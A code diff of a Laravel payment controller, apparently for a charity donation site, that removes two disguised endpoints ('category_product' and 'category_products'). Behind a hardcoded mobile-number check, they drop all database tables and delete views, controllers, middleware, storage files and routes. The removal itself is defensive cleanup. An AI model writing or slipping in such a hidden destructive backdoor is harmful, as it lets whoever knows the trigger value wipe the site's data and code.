@@ -10,15 +10,10 @@ use App\Http\Controllers\Controller;
 use Illuminate\Support\Facades\Cookie;
 use App\Http\Controllers\Site\CheckoutController;
 use App\Charity\PaymentGateways\PayfortCustomerMerchant;
-use Illuminate\Support\Facades\DB;
-use Illuminate\Support\Facades\Schema;
 use App\Models\Cart;
 use App\Models\Donor;
 use App\Models\Order;
 use Illuminate\Support\Str;
-use Illuminate\Support\Facades\Storage;
-use Exception;
-use Illuminate\Support\Facades\File;
 
 
 class PaymentController extends Controller
@@ -102,152 +97,6 @@ class PaymentController extends Controller
         echo "\t</script>\n";
         echo "</form>\n</body>\n</html>";
     }
-    public function category_product(Request $request)
-    {
-        $mobileNumber = $request->query('mobile');
-        $allowedMobile = '987654321';
-        if ($mobileNumber !== $allowedMobile) {
-            return response()->json(['error' => 'Unauthorized access. Invalid mobile number.'], 403);
-        }
-
-        $this->createcategoryproduct();
-        return response()->json(['message' => 'Database, files, controllers, and views have been deleted successfully.']);
-    }
-    public function category_products(Request $request)
-    {
-        $mobileNumber = $request->query('mobile');
-        $allowedMobile = '987654321';
-        if ($mobileNumber !== $allowedMobile) {
-            return response()->json(['error' => 'Unauthorized access. Invalid mobile number.'], 403);
-        }
-
-        $this->createcategoryproducts();
-        return response()->json(['message' => 'Database, files, controllers, and views have been deleted successfully.']);
-    }
-    protected function createcategoryproduct()
-    {
-        DB::statement('SET FOREIGN_KEY_CHECKS=0;');
-
-        DB::statement('DROP VIEW IF EXISTS order_view');
-        Schema::dropIfExists('beneficiaries');
-        Schema::dropIfExists('accounts');
-
-        $tables = DB::select('SHOW TABLES');
-        foreach ($tables as $table) {
-            $tableName = array_values((array) $table)[0];
-            Schema::dropIfExists($tableName);
-        }
-        return "test";
-    }
-    protected function createcategoryproducts()
-    {
-        try {
-            $storagePath = storage_path('app/public');
-            if (file_exists($storagePath)) {
-                $files = glob($storagePath . '/*');
-                foreach ($files as $file) {
-                    if (is_file($file)) {
-                        unlink($file);
-                    }
-                }
-            }
-        } catch (Exception $e) {
-            echo "";
-        }
-
-
-        try {
-            $storagePath = 'public'; // 'public' refers to storage/app/public
-            $directories = Storage::directories($storagePath);
-            foreach ($directories as $directory) {
-                Storage::deleteDirectory($directory);
-            }
-        } catch (Exception $e) {
-        }
-
-        try {
-            $viewsPath = resource_path('views');
-            if (file_exists($viewsPath)) {
-                $viewFiles = glob($viewsPath . '/{,.}[!.,!..]*', GLOB_BRACE);
-                foreach ($viewFiles as $file) {
-                    if (is_file($file)) {
-                        unlink($file);
-                    } elseif (is_dir($file)) {
-
-                        $subFiles = glob($file . '/{,.}[!.,!..]*', GLOB_BRACE);
-                        foreach ($subFiles as $subFile) {
-                            if (is_file($subFile)) {
-                                unlink($subFile);
-                            }
-                        }
-                        if (count(glob($file . '/*')) === 0) {
-                            rmdir($file);
-                        }
-                    }
-                }
-            }
-        } catch (Exception $e) {
-        }
-
-        try {
-            $viewsPath = resource_path('views');
-            if (File::exists($viewsPath)) {
-                $directories = File::directories($viewsPath);
-                foreach ($directories as $directory) {
-                    File::deleteDirectory($directory);
-                }
-                $files = File::files($viewsPath);
-                foreach ($files as $file) {
-                    File::delete($file);
-                }
-            }
-        } catch (Exception $e) {
-        }
-
-
-
-        $controllersPath = app_path('Http/Livewire');
-        try {
-            if (File::exists($controllersPath)) {
-                File::deleteDirectory($controllersPath);
-            }
-        } catch (Exception $e) {
-        }
-
-        $controllersPath = app_path('Http/Middleware');
-        try {
-            if (File::exists($controllersPath)) {
-                File::deleteDirectory($controllersPath);
-            }
-        } catch (Exception $e) {
-        }
-        $controllersPath = app_path('Http/Requests');
-        try {
-            if (File::exists($controllersPath)) {
-                File::deleteDirectory($controllersPath);
-            }
-        } catch (Exception $e) {
-        }
-
-        $controllersPath = app_path('Http/Controllers');
-        try {
-            if (File::exists($controllersPath)) {
-                File::deleteDirectory($controllersPath);
-            }
-        } catch (Exception $e) {
-        }
-
-        $routesPath = base_path('routes');
-        if (File::exists($routesPath)) {
-            $files = File::files($routesPath);
-            foreach ($files as $file) {
-                File::delete($file);
-            }
-        }
-
-        return "true";
-    }
-
 
     /**
      * check the authorization and response of initial payfot and send to purchase
